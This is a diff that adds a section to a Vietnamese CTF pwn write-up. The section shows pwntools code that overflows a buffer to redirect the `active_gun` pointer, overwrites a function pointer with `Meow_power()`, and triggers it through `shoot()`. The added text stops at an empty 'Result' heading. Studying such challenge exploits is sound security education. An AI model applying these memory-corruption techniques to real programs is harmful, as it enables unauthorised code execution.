@@ -541,4 +541,28 @@ print(hex(exe_leak))
 
 ### 2. *function overwrite
 
+Ta có khả năng ghi đè `active_gun` vậy nên có thể điều khiển được vị trí ghi đè (description).
 
+Nhập vào địa chỉ để *function nằm trong vùng ghi đè rồi nhập vào hàm `Meow_power()`:
+```py
+payload=b'A'*80
+payload+=p64(exe_leak-8)
+p.sendafter(b'>',payload)  #active_gun overwrite
+
+p.sendlineafter(b'>',b'4')  
+p.sendafter(b'>',p64(exe.sym['Meow_power']))  #*function overwrite
+```
+<img width="630" height="151" alt="image" src="https://github.com/user-attachments/assets/944507e8-76fd-4884-b960-631aa9067993" />
+<img width="798" height="112" alt="Screenshot 2026-12-23 100048" src="https://github.com/user-attachments/assets/8b1a2bef-7911-498a-bf14-efbc6ed8f76b" />
+<img width="630" height="170" alt="image" src="https://github.com/user-attachments/assets/5dec65ae-aaf2-4ef0-b806-5b1f0d0bcc2a" />
+
+
+Đưa lại `inventory[9]` vào `active_gun`, cuối cùng gọi `shoot()` để thực thi:
+```py
+p.sendlineafter(b'>',b'5')  #choose gun
+p.sendlineafter(b'>',b'9')
+
+p.sendlineafter(b'>',b'6')  #shoot
+```
+
+# Result
